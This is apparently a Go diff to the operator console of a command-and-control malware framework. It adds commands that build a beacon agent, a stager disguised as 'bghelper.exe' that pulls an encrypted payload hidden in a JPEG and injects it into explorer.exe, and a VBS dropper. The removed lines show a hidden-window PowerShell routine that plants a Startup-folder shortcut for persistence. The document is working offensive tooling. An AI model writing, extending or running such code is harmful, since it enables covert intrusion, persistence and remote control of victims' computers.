@@ -20,6 +20,7 @@ import (
 	"server/db"
 	"server/listeners"
 	"server/notify"
+	"server/persist"
 	"server/stage"
 	"server/tasks"
 )
@@ -281,7 +282,9 @@ func (c *console) printHelp() {
 	b.WriteString(line("global add <json>", "broadcast a task to every agent (once, incl. new ones)"))
 	b.WriteString(line("global list", "list global broadcast tasks"))
 	b.WriteString(line("global clear", "clear global broadcast tasks"))
-	b.WriteString(line("build agent <host> <port>", "build beacon (agent.exe/agent.dll) with C2 host:port"))
+	b.WriteString(line("build agent <host> <port> [dll|exe|both]", "build beacon (agent.dll/agent.exe)"))
+	b.WriteString(line("build stager <host> <port> [out] [path] [target]", "build bghelper.exe stager"))
+	b.WriteString(line("build image [payload]", "encrypt payload into staging image (test.jpg)"))
 	b.WriteString(line("build dropper <stager|beacon> <host> <port> <payload> [shellcode]", "build script.vbs dropper"))
 	b.WriteString(line("task <id> shell start|read|stop", "shell lifecycle"))
 	b.WriteString(line("task <id> shell exec <command>", "run a command in the shell"))
@@ -514,24 +517,7 @@ func (c *console) persistCmd(args []string) {
 		return
 	}
 	exePath := strings.Join(args[2:], " ")
-
-	name := exePath
-	if idx := strings.LastIndex(name, "\\"); idx >= 0 {
-		name = name[idx+1:]
-	}
-	if idx := strings.LastIndex(name, "."); idx > 0 {
-		name = name[:idx]
-	}
-	if name == "" {
-		name = "payload"
-	}
-	name += ".lnk"
-
-	ps := fmt.Sprintf(
-		"$l=[Environment]::GetFolderPath('Startup')+'\\%s';$s=(New-Object -ComObject WScript.Shell).CreateShortcut($l);$s.TargetPath='%s';$s.Save()",
-		name, exePath,
-	)
-	full := "powershell -NoProfile -WindowStyle Hidden -Command \"" + ps + "\""
+	name, full := persist.StartupShortcut(exePath)
 
 	if err := tasks.TaskAdd(agentID, map[string]any{"shell": map[string]any{"action": "exec", "data": full}}); err != nil {
 		c.Error("failed to queue task: " + err.Error())
@@ -758,29 +744,99 @@ func (c *console) globalCmd(args []string) {
 }
 
 func (c *console) buildCmd(args []string) {
-	if len(args) < 4 {
-		c.Error("usage: build agent|dropper <...> <host> <port>")
+	if len(args) < 2 {
+		c.Error("usage: build agent|stager|image|dropper <...>")
 		return
 	}
 
 	switch args[1] {
 	case "agent":
 		if len(args) < 4 {
-			c.Error("usage: build agent <host> <port>")
+			c.Error("usage: build agent <host> <port> [dll|exe|both]")
 			return
 		}
 		host, port := args[2], args[3]
+		target := "both"
+		if len(args) >= 5 {
+			target = args[4]
+		}
+		if target != "dll" && target != "exe" && target != "both" {
+			c.Error("target must be dll, exe or both")
+			return
+		}
 		root, err := repoRoot()
 		if err != nil {
 			c.Error(err.Error())
 			return
 		}
 		script := filepath.Join(root, "beacon", "build_agent.py")
-		if err := runPython(script, host, port); err != nil {
+		if err := runPython(script, host, port, "--target", target); err != nil {
 			c.Error("agent build failed: " + err.Error())
 			return
 		}
 		c.Success("agent build finished: " + filepath.Join(root, "beacon", "builds", "agents"))
+
+	case "stager":
+		if len(args) < 4 {
+			c.Error("usage: build stager <host> <port> [out] [path] [target]")
+			return
+		}
+		host, port := args[2], args[3]
+		outName := "bghelper.exe"
+		path := "/img/logo.jpg"
+		target := "explorer.exe"
+		if len(args) >= 5 {
+			outName = args[4]
+		}
+		if len(args) >= 6 {
+			path = args[5]
+		}
+		if len(args) >= 7 {
+			target = args[6]
+		}
+		root, err := repoRoot()
+		if err != nil {
+			c.Error(err.Error())
+			return
+		}
+		script := filepath.Join(root, "loader", "exe_stager", "build.py")
+		pargs := []string{"--host", host, "--port", port, "--out", outName, "--path", path, "--target", target}
+		if err := runPython(script, pargs...); err != nil {
+			c.Error("stager build failed: " + err.Error())
+			return
+		}
+		c.Success("stager built: " + filepath.Join(root, "loader", "exe_stager", "builds", outName))
+
+	case "image":
+		payload := filepath.Join("beacon", "builds", "agents", "agent.dll")
+		if len(args) >= 3 {
+			payload = args[2]
+			if payload == "agent.dll" || payload == "agent.exe" {
+				payload = filepath.Join("beacon", "builds", "agents", payload)
+			}
+		}
+		root, err := repoRoot()
+		if err != nil {
+			c.Error(err.Error())
+			return
+		}
+		if !filepath.IsAbs(payload) {
+			payload = filepath.Join(root, payload)
+		}
+		srcAbs, _ := filepath.Abs(payload)
+		dstAbs, _ := filepath.Abs(stage.PayloadPath())
+		if srcAbs != dstAbs {
+			if err := copyFileTo(payload, stage.PayloadPath()); err != nil {
+				c.Error("copy payload: " + err.Error())
+				return
+			}
+		}
+		img, err := stage.Build()
+		if err != nil {
+			c.Error("build image: " + err.Error())
+			return
+		}
+		c.Success(fmt.Sprintf("image built (%d bytes) from %s — %s", len(img), filepath.Base(payload), stage.OutputPath()))
 
 	case "dropper":
 		if len(args) < 6 {
